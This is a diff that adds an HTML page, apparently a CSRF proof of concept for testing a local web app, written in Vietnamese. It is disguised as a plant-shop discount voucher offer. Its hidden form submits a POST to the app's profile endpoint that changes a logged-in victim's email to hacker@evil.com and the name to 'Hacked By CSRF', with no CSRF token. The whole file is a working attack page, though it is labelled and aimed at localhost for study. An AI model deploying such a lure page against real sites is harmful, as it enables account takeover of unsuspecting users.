@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+  <meta charset="UTF-8" />
+  <title>Trang Khuyến Mãi Cây Cảnh (CSRF Trap PoC)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; max-width: 620px; margin: 60px auto; padding: 24px; background: #fff8f6; color: #1e3a2f; }
+    .card { background: #fff; border: 2px dashed #c86d51; border-radius: 16px; padding: 24px; }
+    button { background: #c86d51; color: #fff; border: none; padding: 12px 24px; border-radius: 999px; font-weight: 600; cursor: pointer; }
+    code { background: #f2efe9; padding: 2px 6px; border-radius: 4px; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h2>🎁 Nhận Voucher Giảm Giá 50% (Trang Bẫy CSRF)</h2>
+    <p>
+      Trang này giả lập một website bên thứ 3 (mở tại <code>http://127.0.0.1:3000/csrf-poc.html</code>)
+      trong khi nạn nhân đang đăng nhập tại <code>http://localhost:3000</code>.
+    </p>
+    <p>
+      Khi bấm nút dưới đây, một form ẩn sẽ tự động gửi yêu cầu <code>POST</code> sang
+      <code>http://localhost:3000/api/account/profile</code> để đổi email nạn nhân thành <code>hacker@evil.com</code>
+      mà <strong>không cần CSRF Token</strong>.
+    </p>
+
+    <form id="csrfForm" action="http://localhost:3000/api/account/profile" method="POST">
+      <input type="hidden" name="fullname" value="Hacked By CSRF" />
+      <input type="hidden" name="email" value="hacker@evil.com" />
+      <button type="submit">Nhận Voucher Ngay!</button>
+    </form>
+  </div>
+</body>
+</html>
